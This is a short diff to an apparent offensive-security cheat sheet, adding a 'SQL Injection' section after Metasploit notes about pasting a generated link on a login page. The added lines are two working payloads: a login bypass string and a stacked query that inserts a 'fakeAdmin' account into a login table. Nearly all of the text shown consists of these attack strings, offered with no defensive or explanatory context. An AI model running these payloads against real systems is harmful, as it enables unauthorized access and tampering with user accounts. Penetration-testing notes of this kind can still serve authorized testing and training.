@@ -1345,6 +1345,10 @@ Metasploit:
 `Copy de generated link and paste on login page.`
 
 
+# SQL Injection
 
+`aaa' or 1=1 --`
+
+`aaa';insert into login values ('fakeAdmin','123456'); --`
 
 
